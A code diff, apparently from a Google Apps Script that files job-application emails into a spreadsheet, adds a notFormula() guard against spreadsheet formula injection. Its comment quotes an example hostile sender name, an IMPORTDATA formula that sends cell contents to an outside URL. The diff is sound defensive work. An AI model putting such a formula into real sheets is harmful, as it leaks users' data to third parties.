@@ -706,8 +706,8 @@ function handleMessage(sheet, m) {
     var named = namedCompany(m, subject, body);
     // Nothing found: a person's name is not the company, and neither is a sender name that reads like a subject
     // ("Update on your Larkspur Application"), so the address goes in, for the review task to fix.
-    var sender = named || (personSender(m) || SENTENCE_SENDER.test(senderName(m)) ? senderAddress(m) : senderName(m));
-    var role = dropCompany(roleFromText(text, sender), sender);
+    var sender = notFormula(named || (personSender(m) || SENTENCE_SENDER.test(senderName(m)) ? senderAddress(m) : senderName(m)));
+    var role = notFormula(dropCompany(roleFromText(text, sender), sender));
     // Anything the patterns couldn't work out is saved (trimmed) for the review task to finish.
     var needsHelp = !named || !role || status === 'Needs review';
     var emailText = trimEmail(m);
@@ -800,6 +800,10 @@ function addNote(range, line) {
   var lines = [line].concat(old ? old.split('\n') : []).slice(0, NOTE_LINES);
   range.setNote(lines.join('\n'));
 }
+// Email text written to a cell must stay text: Sheets runs a value starting with "=" as a formula (and treats a
+// leading "+", "-" or "@" as one too), so a sender named =IMPORTDATA("https://…"&B2) could send the sheet away.
+// Real company names and job titles never start with these, so they are dropped.
+function notFormula(s) { return String(s || '').replace(/^[\s=+\-@]+/, ''); }
 function clip(s, n) { s = String(s).replace(/\s+/g, ' ').trim(); return s.length > n ? s.slice(0, n - 1) + '…' : s; }
 function emailWhy(m) {
   return 'email ' + stamp(m.getDate()) + ' from ' +
